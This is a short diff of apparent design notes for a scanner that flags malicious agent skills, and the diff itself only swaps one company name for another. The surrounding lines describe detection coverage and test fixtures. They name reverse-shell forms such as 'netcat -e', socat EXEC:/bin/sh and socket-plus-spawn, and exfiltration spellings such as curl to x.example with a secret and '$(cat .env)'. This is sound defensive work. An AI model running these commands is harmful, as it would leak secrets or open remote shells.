@@ -193,7 +193,7 @@ FAILs, as does prose naming both halves on one line. Not covered: node
 `net.Socket` plus `child_process.spawn`, php `proc_open`/`popen`, and aliased
 python imports (`import socket as s; ... p.call(["sh"])`).
 
-None of Aeon's first-party skills open a socket and spawn a shell on one line, so no
+None of Diel Cloud's first-party skills open a socket and spawn a shell on one line, so no
 verdict changes. Fixtures: `malicious-python-revshell` and `malicious-perl-ruby-revshell`
 (FAIL), `benign-socket-server` (a local listener, a socket next to a `filesystem(`
 call, and a test-runner call, PASS).
@@ -269,7 +269,7 @@ flag, so the command-execution rule above never saw them:
 
 Still not covered: `netcat -e cmd.exe` (a bare non-shell program name).
 
-None of Aeon's first-party skills use these forms, so no verdict changes. Fixtures:
+None of Diel Cloud's first-party skills use these forms, so no verdict changes. Fixtures:
 `malicious-nc-revshell`, `malicious-nc-revshell-path` (`/usr/bin/nc -e`),
 `malicious-socat-revshell` and `malicious-socat-revshell-quoted` (`'EXEC:/bin/sh'`),
 `malicious-nc-backpipe-revshell` (both FIFO spellings) and `malicious-nc-pipe-shell`
@@ -302,7 +302,7 @@ Not covered: a secret in the URL path (`curl https://x.example/c/$KEY`) or a cus
 
 Also not covered by these rules: a secret built into the request body by command substitution (`-d "{\"content\":\"$(cat .env)\"}"`). It passes on `main` too.
 
-None of Aeon's first-party skills use these forms, so no verdict changes. Fixtures: `malicious-exfil-file-upload` (one line per new spelling), `benign-file-upload` (every false positive found in review, one per line).
+None of Diel Cloud's first-party skills use these forms, so no verdict changes. Fixtures: `malicious-exfil-file-upload` (one line per new spelling), `benign-file-upload` (every false positive found in review, one per line).
 
 ## Base64-decoded code piped into a shell
 
